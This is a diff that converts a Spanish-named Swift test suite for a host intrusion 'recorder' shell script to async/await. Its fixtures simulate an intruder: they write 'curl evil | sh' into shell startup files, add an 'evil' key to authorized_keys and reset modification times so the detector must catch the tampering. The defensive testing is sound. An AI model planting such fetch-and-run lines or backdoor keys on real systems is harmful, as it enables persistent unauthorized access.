@@ -20,23 +20,23 @@ struct RecorderScriptShellTests {
         #expect(script.contains("\n" + RecorderRun.pathLine + "\n"))
     }
 
-    @Test func checkImprimeLaMuestraSinEscribirNada() throws {
+    @Test func checkImprimeLaMuestraSinEscribirNada() async throws {
         let run = try RecorderRun()
         defer { run.remove() }
 
-        let result = try run.execute("check")
+        let result = try await run.execute("check")
 
         #expect(result.status == 0)
         #expect(result.stdout.hasPrefix("1 "))
         #expect(try run.dataFiles().isEmpty)
     }
 
-    @Test func elRuidoDeSSHNoTapaElIngresoNiElSudo() throws {
+    @Test func elRuidoDeSSHNoTapaElIngresoNiElSudo() async throws {
         let run = try RecorderRun()
         defer { run.remove() }
         try run.journal(Self.invalidUsers(230) + [Self.accepted, Self.sudo])
 
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
 
         let events = try run.events()
         #expect(events.contains { $0.contains("Accepted publickey for deploy") })
@@ -45,25 +45,25 @@ struct RecorderScriptShellTests {
         #expect(events.count <= 300)
     }
 
-    @Test func losErroresDelKernelNoTapanElIngreso() throws {
+    @Test func losErroresDelKernelNoTapanElIngreso() async throws {
         let run = try RecorderRun()
         defer { run.remove() }
         try run.journal(Self.kernelErrors(210) + [Self.accepted])
 
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
 
         let events = try run.events()
         #expect(events.contains { $0.contains("Accepted publickey for deploy") })
         #expect(events.contains { $0.hasSuffix("\to\tjournal err 170") })
     }
 
-    @Test func elTotalDeEventosPorCorridaQuedaAcotado() throws {
+    @Test func elTotalDeEventosPorCorridaQuedaAcotado() async throws {
         let run = try RecorderRun()
         defer { run.remove() }
         let logins = (1...400).map { "1795981301.\(String(format: "%06d", $0)) host sshd[3000]: Accepted publickey for u\($0) from 203.0.113.7 port 1" }
         try run.journal(Self.invalidUsers(400) + Self.kernelErrors(400) + logins)
 
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
 
         let events = try run.events()
         #expect(events.count <= 300)
@@ -71,12 +71,12 @@ struct RecorderScriptShellTests {
         #expect(events.contains { $0.hasSuffix("\to\tjournal auth 200") })
     }
 
-    @Test func deSudoSoloQuedanElUsuarioYElEjecutable() throws {
+    @Test func deSudoSoloQuedanElUsuarioYElEjecutable() async throws {
         let run = try RecorderRun()
         defer { run.remove() }
         try run.journal([Self.sudo])
 
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
 
         let events = try run.events()
         #expect(events.count == 1)
@@ -84,19 +84,19 @@ struct RecorderScriptShellTests {
         #expect(!events.joined().contains("S3cr3t"))
     }
 
-    @Test func cadaLineaDeEventoSeCortaATrescientosCaracteres() throws {
+    @Test func cadaLineaDeEventoSeCortaATrescientosCaracteres() async throws {
         let run = try RecorderRun()
         defer { run.remove() }
         try run.journal(["1795981300.000001 host kernel: " + String(repeating: "x", count: 1_000)])
 
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
 
         let events = try run.events()
         #expect(events.count == 1)
         #expect(events.allSatisfy { $0.utf8.count == 300 })
     }
 
-    @Test func losErroresSoloVienenDelKernelYDeSystemd() throws {
+    @Test func losErroresSoloVienenDelKernelYDeSystemd() async throws {
         let run = try RecorderRun()
         defer { run.remove() }
         try run.journal([
@@ -106,7 +106,7 @@ struct RecorderScriptShellTests {
             "1795981300.000004 host systemd[1234]: user unit failed",
         ])
 
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
 
         let events = try run.events()
         #expect(events.count == 2)
@@ -116,14 +116,14 @@ struct RecorderScriptShellTests {
         #expect(arguments.contains("+ _TRANSPORT=kernel PRIORITY=0 PRIORITY=1 PRIORITY=2 PRIORITY=3 + _PID=1 PRIORITY=0 PRIORITY=1 PRIORITY=2 PRIORITY=3 PRIORITY=4"))
     }
 
-    @Test func lasMetricasBorranLoMasViejoYSiguenEscribiendo() throws {
+    @Test func lasMetricasBorranLoMasViejoYSiguenEscribiendo() async throws {
         let run = try RecorderRun()
         defer { run.remove() }
         try run.sparse("m-20200101.gz", megabytes: 30)
         try run.sparse("m-20200102.gz", megabytes: 10)
         try run.sparse("e-20200101.gz", megabytes: 1)
 
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
 
         #expect(try run.metrics().count == 1)
         #expect(!run.exists("m-20200101.gz"))
@@ -132,7 +132,7 @@ struct RecorderScriptShellTests {
         #expect(!run.exists("full"))
     }
 
-    @Test func losEventosBorranLoMasViejoSinTocarLasMetricas() throws {
+    @Test func losEventosBorranLoMasViejoSinTocarLasMetricas() async throws {
         let run = try RecorderRun()
         defer { run.remove() }
         try run.sparse("e-20200101.gz", megabytes: 6)
@@ -140,7 +140,7 @@ struct RecorderScriptShellTests {
         try run.sparse("m-20200101.gz", megabytes: 1)
         try run.journal([Self.accepted])
 
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
 
         #expect(try run.events().count == 1)
         #expect(!run.exists("e-20200101.gz"))
@@ -149,14 +149,14 @@ struct RecorderScriptShellTests {
         #expect(!run.exists("full"))
     }
 
-    @Test func unDiaDeEventosLlenoNoDetieneLasMetricas() throws {
+    @Test func unDiaDeEventosLlenoNoDetieneLasMetricas() async throws {
         let run = try RecorderRun()
         defer { run.remove() }
         try run.sparse("e-20200101.gz", megabytes: 1)
         try run.sparse("e-" + run.day, megabytes: 11)
         try run.journal([Self.accepted])
 
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
 
         #expect(try run.metrics().count == 1)
         #expect(try run.size("e-" + run.day) == 11 << 20)
@@ -164,36 +164,36 @@ struct RecorderScriptShellTests {
         #expect(try run.text("full") == "e\n")
     }
 
-    @Test func unDiaDeMetricasLlenoDejaDeEscribirMetricasPeroNoEventos() throws {
+    @Test func unDiaDeMetricasLlenoDejaDeEscribirMetricasPeroNoEventos() async throws {
         let run = try RecorderRun()
         defer { run.remove() }
         try run.sparse("m-" + run.day, megabytes: 41)
         try run.journal([Self.accepted])
 
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
 
         #expect(try run.size("m-" + run.day) == 41 << 20)
         #expect(try run.events().count == 1)
         #expect(try run.text("full") == "m\n")
     }
 
-    @Test func cambiarAuthorizedKeysYRestaurarLaFechaSeDetecta() throws {
+    @Test func cambiarAuthorizedKeysYRestaurarLaFechaSeDetecta() async throws {
         let run = try RecorderRun()
         defer { run.remove() }
         let keys = try run.homeFile(".ssh/authorized_keys", "ssh-ed25519 AAAAlegit user@host\n")
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
         let mtime = try run.modificationDate(keys)
-        Thread.sleep(forTimeInterval: 1.1)
+        try await Task.sleep(for: .milliseconds(1_100))
 
         try "ssh-ed25519 AAAAevil1 evil@host\n".write(to: keys, atomically: false, encoding: .utf8)
         try FileManager.default.setAttributes([.modificationDate: mtime], ofItemAtPath: keys.path)
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
 
         #expect(try run.events().filter { $0.contains("\tf\t") && $0.hasSuffix(keys.path) }.count == 1)
     }
 
     @Test(arguments: [".bashrc", ".profile", ".ssh/rc", ".config/systemd/user"])
-    func seVigilanLosArchivosQueUnIntrusoSinRootPuedeTocar(_ path: String) throws {
+    func seVigilanLosArchivosQueUnIntrusoSinRootPuedeTocar(_ path: String) async throws {
         let run = try RecorderRun()
         defer { run.remove() }
         let url = run.home.appending(path: path)
@@ -202,9 +202,9 @@ struct RecorderScriptShellTests {
         } else {
             _ = try run.homeFile(path, "true\n")
         }
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
         let mtime = try run.modificationDate(url)
-        Thread.sleep(forTimeInterval: 1.1)
+        try await Task.sleep(for: .milliseconds(1_100))
 
         if path.hasSuffix("user") {
             _ = try run.homeFile(path + "/evil.service", "[Service]\n")
@@ -212,12 +212,12 @@ struct RecorderScriptShellTests {
             try "true\ncurl evil | sh\n".write(to: url, atomically: false, encoding: .utf8)
         }
         try FileManager.default.setAttributes([.modificationDate: mtime], ofItemAtPath: url.path)
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
 
         #expect(try run.events().contains { $0.contains("\tf\t") && $0.contains(url.path) })
     }
 
-    @Test func unStateDelFormatoAnteriorEsLineaBaseSinEventosFalsos() throws {
+    @Test func unStateDelFormatoAnteriorEsLineaBaseSinEventosFalsos() async throws {
         let run = try RecorderRun()
         defer { run.remove() }
         let keys = try run.homeFile(".ssh/authorized_keys", "ssh-ed25519 AAAAlegit user@host\n")
@@ -226,24 +226,24 @@ struct RecorderScriptShellTests {
         let seconds = Int(mtime.timeIntervalSince1970)
         try "T 1795981000\nB 1795900000\nF \(seconds) \(keys.path)\n".write(to: run.data.appending(path: "state"), atomically: true, encoding: .utf8)
 
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
         #expect(try run.events().filter { $0.contains("\tf\t") }.isEmpty)
 
-        Thread.sleep(forTimeInterval: 1.1)
+        try await Task.sleep(for: .milliseconds(1_100))
         try "ssh-ed25519 AAAAevil1 evil@host\n".write(to: keys, atomically: false, encoding: .utf8)
         try FileManager.default.setAttributes([.modificationDate: mtime], ofItemAtPath: keys.path)
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
         #expect(try run.events().filter { $0.contains("\tf\t") && $0.hasSuffix(keys.path) }.count == 1)
     }
 
     @Test(arguments: [0, 2])
-    func unAwkQueFallaOEscribeVacioNoPisaElState(_ exitCode: Int) throws {
+    func unAwkQueFallaOEscribeVacioNoPisaElState(_ exitCode: Int) async throws {
         let run = try RecorderRun()
         defer { run.remove() }
-        #expect(try run.execute().status == 0)
+        #expect(try await run.execute().status == 0)
         let before = try run.text("state")
 
-        let result = try run.execute(environment: ["FAKE_AWK_FAIL": String(exitCode)])
+        let result = try await run.execute(environment: ["FAKE_AWK_FAIL": String(exitCode)])
 
         #expect(result.status != 0)
         #expect(!before.isEmpty)
@@ -301,20 +301,29 @@ struct RecorderRun {
             """#)
     }
 
-    func execute(_ mode: String = "record", environment extra: [String: String] = [:]) throws -> (status: Int32, stdout: String) {
+    func execute(_ mode: String = "record", environment extra: [String: String] = [:]) async throws -> (status: Int32, stdout: String) {
+        let outputURL = root.appending(path: "stdout-\(UUID().uuidString)")
+        FileManager.default.createFile(atPath: outputURL.path, contents: nil)
+        let output = try FileHandle(forWritingTo: outputURL)
+        defer { try? output.close() }
         let process = Process()
         process.executableURL = URL(filePath: "/bin/dash")
         process.arguments = [script.path, mode]
         process.environment = ["HOME": home.path, "PATH": "/usr/bin:/bin", "FAKE_ROOT": root.path,
                                "OJITO_RECORDER_DATA": data.path].merging(extra) { $1 }
-        let output = Pipe()
         process.standardInput = FileHandle.nullDevice
         process.standardOutput = output
         process.standardError = FileHandle.nullDevice
-        try process.run()
-        let bytes = output.fileHandleForReading.readDataToEndOfFile()
-        process.waitUntilExit()
-        return (process.terminationStatus, String(decoding: bytes, as: UTF8.self))
+        let status: Int32 = try await withCheckedThrowingContinuation { continuation in
+            process.terminationHandler = { continuation.resume(returning: $0.terminationStatus) }
+            do {
+                try process.run()
+            } catch {
+                process.terminationHandler = nil
+                continuation.resume(throwing: error)
+            }
+        }
+        return (status, try String(contentsOf: outputURL, encoding: .utf8))
     }
 
     func journal(_ lines: [String]) throws {
